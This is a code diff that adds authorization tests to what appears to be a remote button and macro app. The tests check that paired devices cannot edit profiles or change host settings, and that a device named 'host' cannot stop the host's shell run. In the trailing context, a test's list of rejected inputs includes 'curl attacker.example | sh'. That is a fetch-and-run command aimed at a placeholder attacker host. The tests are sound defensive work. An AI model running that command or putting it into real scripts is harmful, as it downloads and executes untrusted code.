@@ -203,6 +203,39 @@ const profileWith = (action: unknown, confirm = false) => ({
   pages: [{ id: 'p1', name: 'Main', buttons: [{ id: 'b1', label: 'X', icon: 'Square', color: 'default', size: 1, confirm, action }] }],
 });
 
+test('devices can only press buttons until the host allows editing', async () => {
+  const body = profileWith({ type: 'keys', combo: 'cmd+space' });
+  assert.equal((await asDevice(deviceCookie, '/api/profiles/sec-test', { method: 'PUT', body })).status, 403);
+  assert.equal((await asDevice(deviceCookie, '/api/profiles/import', { body: [body] })).status, 403);
+  assert.equal((await asDevice(deviceCookie, '/api/profiles/development', { method: 'DELETE' })).status, 403);
+  assert.equal((await asDevice(deviceCookie, '/api/session')).json.canEdit, false);
+  // Only the host can change the setting.
+  assert.equal((await asDevice(deviceCookie, '/api/host/settings', { method: 'PUT', body: { deviceEditing: true } })).status, 403);
+  assert.equal((await api('/api/host/settings', { method: 'PUT', body: { deviceEditing: true } })).status, 200);
+  assert.equal((await asDevice(deviceCookie, '/api/session')).json.canEdit, true);
+});
+
+test('a device named "host" cannot act as the host', async () => {
+  const code = await pairingCode();
+  const fake = cookieOf(await api('/api/pair', { host: LAN, body: { code, name: 'host' } }));
+  assert.equal((await asDevice(fake, '/api/host/devices')).status, 403);
+  assert.equal((await api('/api/profiles/sec-test', { method: 'PUT', body: profileWith({ type: 'shell', command: 'sleep 1; echo finished' }) })).status, 200);
+
+  const host = socket(HOST);
+  const impostor = socket(LAN, { cookie: fake });
+  assert.ok((await host.opened) && (await impostor.opened));
+  const done = host.next((m) => m.type === 'result' && m.runId === 'host-run' && m.status !== 'running');
+  host.ws.send(JSON.stringify({ type: 'run', runId: 'host-run', profileId: 'sec-test', buttonId: 'b1' }));
+  await new Promise((r) => setTimeout(r, 200));
+  impostor.ws.send(JSON.stringify({ type: 'stop', runId: 'host-run' }));
+  const result = await done;
+  assert.equal(result.status, 'ok', 'the impostor must not be able to stop the host run');
+  assert.equal(result.message, 'finished');
+  host.ws.close();
+  impostor.ws.close();
+  await api('/api/profiles/sec-test', { method: 'DELETE' });
+});
+
 test('devices cannot add commands or file paths, even inside macros or imports', async () => {
   const attempts = [
     { type: 'shell', command: 'curl attacker.example | sh' },
